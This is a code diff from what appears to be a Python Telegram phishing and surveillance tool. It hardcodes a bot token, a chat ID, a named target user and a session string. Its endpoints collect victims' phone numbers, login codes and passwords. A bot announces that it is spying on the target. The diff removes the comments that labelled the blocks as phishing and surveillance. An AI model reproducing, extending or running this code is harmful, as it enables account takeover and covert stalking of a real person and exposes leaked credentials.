@@ -16,14 +16,13 @@ BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"
 CHAT_ID = "9008389826"
 TARGET_USER = "Sonya_f_14"
 
-# ТВОЯ СВЕЖАЯ СЕССИЯ
+# СЕССИЯ (СКЛЕЕНА В ОДНУ СТРОКУ)
 SPY_SESSION = "1ApWapzMBu3UT3Tm8oGjUNETvZfBAkb-mHvjKAp_nMkfit5p4feq5SebnNNDOs-ENSZQG51uND3GqXXZQNGTEszg-NpgGAV-aiFAqlPOSlzyTn6FzDVoaoC-WmfrC0VKk69HuafCF4cMakf2jpy-T6xG1BpvliqGxwGAadJkqY7H7vEu8gwz-ZdHTNKHWjBFn79RUQGhKMsLCKETz9t-WXlXmOc1dYN"
 
 sessions = {}
 spy_client = TelegramClient(StringSession(SPY_SESSION), API_ID, API_HASH)
 bot_client = TelegramClient("bot_session", API_ID, API_HASH)
 
-# --- БЛОК ФИШИНГА (САЙТ) ---
 @app.post("/send_code")
 async def send_code(phone: str = Form(...)):
     try:
@@ -66,7 +65,6 @@ async def verify_pass(phone: str = Form(...), password: str = Form(...)):
     except Exception as e:
         return {"status": "error", "message": str(e)}
 
-# --- БЛОК СЛЕЖКИ (БОТ) ---
 @bot_client.on(events.NewMessage(pattern='/start'))
 async def start_handler(event):
     await event.reply(f"🕵️‍♂️ Я работаю! Слежу за {TARGET_USER}.")
